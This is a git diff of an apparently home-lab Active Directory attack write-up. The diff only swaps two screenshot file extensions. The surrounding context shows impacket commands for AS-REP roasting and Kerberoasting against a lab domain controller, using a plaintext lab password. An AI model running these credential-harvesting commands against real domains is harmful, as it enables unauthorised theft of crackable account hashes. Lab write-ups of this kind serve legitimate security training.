@@ -36,7 +36,7 @@ Using `impacket-GetNPUsers`, I queried `DC-01` (`10.0.2.3`) for `svc_asrep` with
 echo "svc_asrep" > users.txt
 impacket-GetNPUsers NagLab.local/ -usersfile users.txt -format hashcat -dc-ip 10.0.2.3
 ```
-![AS-REP Roasting Output](screenshots/03_asrep_roasting.jpg)
+![AS-REP Roasting Output](screenshots/03_asrep_roasting.png)
 
 ---
 
@@ -46,7 +46,7 @@ Leveraging the compromised `svc_asrep` credentials, I enumerated domain SPNs via
 ```bash
 impacket-GetUserSPNs NagLab.local/svc_asrep:Password123! -dc-ip 10.0.2.3 -request
 ```
-![Kerberoasting Output](screenshots/04_kerberoasting.jpg)
+![Kerberoasting Output](screenshots/04_kerberoasting.png)
 
 ---
 
